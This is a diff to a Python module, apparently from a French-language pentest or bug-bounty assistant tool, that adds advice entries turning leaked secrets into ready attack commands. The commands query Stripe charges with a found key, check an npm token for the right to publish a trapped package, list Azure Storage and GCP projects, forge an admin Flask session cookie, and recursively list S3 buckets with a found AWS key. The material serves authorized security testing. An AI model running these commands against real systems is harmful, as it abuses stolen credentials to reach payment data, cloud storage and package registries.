@@ -856,6 +856,21 @@ _SECRET_ADVICE = {
                                       f"?address=test&key={secret}'",
         "medium",
     ),
+    "Clé API Stripe": (
+        "Utiliser la clé API Stripe trouvée",
+        "L'API Stripe s'authentifie en Basic Auth avec la clé comme identifiant (pas de mot de "
+        "passe). Une clé sk_live_/rk_live_ donne accès à de vraies données de paiement ; une "
+        "sk_test_/rk_test_ reste dans le bac à sable.",
+        lambda secret, user, target: f"curl -s https://api.stripe.com/v1/charges -u '{secret}:'",
+        "high",
+    ),
+    "Jeton npm": (
+        "Utiliser le jeton npm trouvé",
+        "Vérifie à qui appartient le jeton et ses droits : un jeton de publication (pas juste "
+        "lecture) permet de publier une version piégée d'un paquet privé de l'organisation.",
+        lambda secret, user, target: f"curl -s https://registry.npmjs.org/-/whoami -H 'Authorization: Bearer {secret}'",
+        "high",
+    ),
     "Jeton JWT": (
         "Décoder et attaquer le jeton JWT trouvé",
         "Décode d'abord les claims (algorithme, expiration, rôle) en base64. Si l'algorithme "
@@ -891,6 +906,33 @@ _SECRET_ADVICE = {
         "L'URI porte déjà l'hôte, le port et les identifiants : connecte-toi avec le client du "
         "bon protocole (mongosh, psql, redis-cli -u, mysql --user=... -p, selon son schéma).",
         lambda secret, user, target: f"echo '{secret}'   # mongosh / psql / redis-cli -u / mysql --> adapte selon le schéma",
+        "high",
+    ),
+    "Chaîne de connexion Azure Storage": (
+        "Utiliser la chaîne de connexion Azure Storage trouvée",
+        "La chaîne entière (AccountName + AccountKey) suffit à lister et télécharger tout le "
+        "contenu du compte de stockage : conteneurs blob, partages fichiers, queues, tables.",
+        lambda secret, user, target: f"export AZURE_STORAGE_CONNECTION_STRING='{secret}' && az storage container list",
+        "high",
+    ),
+    "Clé de service GCP": (
+        "Utiliser le compte de service GCP trouvé",
+        "L'email en @*.iam.gserviceaccount.com signale un compte de service : sauvegarde le JSON "
+        "complet qui l'entoure (il contient aussi private_key et project_id, souvent juste à côté) "
+        "dans un fichier, puis active-le. Un compte de service a parfois des droits larges sur le "
+        "projet (jusqu'à owner).",
+        lambda secret, user, target: f"# JSON complet du compte de service ({secret}) à sauver dans key.json\n"
+                                      "gcloud auth activate-service-account --key-file=key.json && gcloud projects list",
+        "high",
+    ),
+    "Clé Flask (SECRET_KEY)": (
+        "Forger un cookie de session Flask signé",
+        "Avec la SECRET_KEY en clair, flask-unsign fabrique un cookie de session valide avec le "
+        "contenu de ton choix (is_admin: True, user: 'admin'...) sans connaître aucun mot de passe. "
+        "Colle le cookie signé obtenu à la place de ta session dans le navigateur. Si tu as un "
+        "cookie mais pas la clé, c'est l'inverse qu'il faut faire (--unsign avec une wordlist).",
+        lambda secret, user, target: "flask-unsign --sign --cookie \"{'logged_in': True, 'is_admin': True}\" "
+                                      f"--secret '{secret}'",
         "high",
     ),
 }
@@ -948,6 +990,24 @@ def _side_quests(state: State) -> list[dict]:
                     "cat": "creds", "title": title, "status": "todo", "severity": severity, "why": why,
                     "command": build_cmd(secret, c.user or "root", state.target), "ref": "",
                     "local": True, "auto": False, "cred_id": c.id})
+    # Clé AWS trouvée (ici ou en JS pendant la recon bug bounty) + bucket S3 déjà repéré par
+    # cloud_enum : la commande toute prête plutôt que deux infos qui restent séparées. Un bucket
+    # déjà confirmé public ne demande aucune clé, donc seuls les autres (protégés/inconnus) comptent.
+    aws_key = next((c.user or c.secret for c in state.creds
+                    if (c.kind == "clé AWS" or c.source.startswith("post-exploit : Clé AWS")) and (c.user or c.secret)), "")
+    if aws_key:
+        names = sorted({a["name"] for a in state.cloud_assets
+                        if a.get("platform") == "aws" and a.get("name") and a.get("access") != "public"})
+        for name in names[:3]:
+            out.append({"id": f"side:cred:aws-bucket:{hashlib.sha256(name.encode()).hexdigest()[:10]}", "line": "side",
+                        "cat": "creds", "title": f"Lister le bucket S3 « {name} » avec la clé AWS trouvée",
+                        "status": "todo", "severity": "high",
+                        "why": f"« {name} » a été repéré comme bucket S3 pendant la recon, et une clé AWS a été "
+                               "trouvée par ailleurs. Un bucket protégé refuse l'accès anonyme mais peut accepter "
+                               "cette clé, avec sa clé secrète.",
+                        "command": f"export AWS_ACCESS_KEY_ID='{aws_key}' AWS_SECRET_ACCESS_KEY='<CLE_SECRETE>' "
+                                   f"&& aws s3 ls s3://{name}/ --recursive",
+                        "ref": "", "local": True, "auto": False})
     return out
 
 
